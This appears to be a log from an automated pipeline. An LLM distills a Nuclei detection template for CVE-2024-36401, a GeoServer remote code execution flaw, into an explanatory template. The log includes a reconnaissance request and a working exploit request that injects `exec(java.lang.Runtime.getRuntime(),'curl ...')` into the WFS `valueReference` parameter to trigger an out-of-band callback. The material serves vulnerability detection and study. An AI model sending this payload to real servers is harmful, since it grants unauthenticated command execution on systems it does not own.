@@ -1,0 +1,49 @@
+2026-08-07 10:15:04,171 - INFO     - Fetching content from URL using undetected-chromedriver: https://raw.githubusercontent.com/projectdiscovery/nuclei-templates/183c7b48f5ce496c54f019e9d4524a80ef0d235e/http/cves/2024/CVE-2024-36401.yaml...
+2026-08-07 10:15:18,754 - INFO     - Found CVE ID(s): CVE-2024-36401
+2026-08-07 10:15:18,979 - INFO     - Requesting LLM to distill thought-template...
+2026-08-07 10:15:22,645 - INFO     - Distilled thought-template:
+### Vulnerability Class: Remote Code Execution in GeoServer prior to 2.25.1, 2.24.3, and 2.23.5 (CVE-2024-36401)
+
+**Core Principle / Root Cause**: The fundamental weakness lies in the unsafe evaluation of user-supplied input (specifically OGC request parameters such as property names) as XPath expressions. GeoServer fails to properly sanitize or restrict the evaluation context, allowing unauthenticated attackers to supply malicious expressions that interact with underlying Java libraries to achieve arbitrary code execution.
+
+**Attack Pattern / Methodology**:
+- **HTTP Endpoint**: The attack targets OGC (Open Geospatial Consortium) service endpoints, notably the Web Feature Service (`/geoserver/wfs`) endpoint.
+- **Payload Structure**: Attackers leverage specific parameters like `service=WFS`, `version=2.0.0`, `request=GetPropertyValue`, and manipulate the `valueReference` (or similar expression evaluation parameters) to inject Java runtime execution payloads (e.g., calling `java.lang.Runtime.getRuntime()`).
+- **Workflow & Parameter Chaining**: Attackers may dynamically extract valid identifiers (such as `typeNames`) from public pages like the MapPreviewPage using initial reconnaissance requests, and then feed those valid type names into the exploitation request to ensure the parameter evaluation pipeline is triggered.
+
+**Detection / Verification Strategy**:
+- **OOB Interaction / Blind RCE**: Verify the vulnerability by sending a benign Out-Of-Band (OOB) payload—such as an HTTP or DNS lookup via `interactsh` utilizing Java's `Runtime.getRuntime()` execution capabilities—and checking for callbacks.
+- **Response Validation**: Look for specific application responses (such as `application/xml` content types) alongside successful OOB triggers that indicate the evaluation engine processed the crafted expression.
+
+**Concrete Example Analysis**:
+The provided Nuclei template demonstrates a two-step flow to exploit CVE-2024-36401:
+
+1. **Reconnaissance / Information Gathering**: 
+   An initial `GET` request retrieves a valid layer or type name from the GeoServer Map Preview page:
+   ```yaml
+   - raw:
+       - |
+         GET /geoserver/web/wicket/bookmarkable/org.geoserver.web.demo.MapPreviewPage HTTP/1.1
+         Host: {{Hostname}}
+
+     host-redirects: true
+     extractors:
+       - type: regex
+         name: typename
+         part: body
+         group: 1
+         regex:
+           - typeName=([^&\]]+)
+         internal: true
+   ```
+
+2. **Exploitation / Payload Injection**:
+   Using the extracted `typename`, the second `GET` request targets the WFS endpoint, injecting a Java execution payload into the `valueReference` parameter:
+   ```yaml
+   - raw:
+       - |
+         @timeout 20s
+         GET /geoserver/wfs?service=WFS&version=2.0.0&request=GetPropertyValue&typeNames={{name}}&valueReference=exec(java.lang.Runtime.getRuntime(),'curl+{{interactsh-url}}') HTTP/1.1
+         Host: {{Hostname}}
+   ```
+   *Why it works*: The parameter `valueReference` is unsafely evaluated as an expression. By passing `exec(java.lang.Runtime.getRuntime(), 'curl+{{interactsh-url}}')`, the underlying expression evaluator executes system commands directly through the Java Runtime environment, resulting in unauthenticated Remote Code Execution.
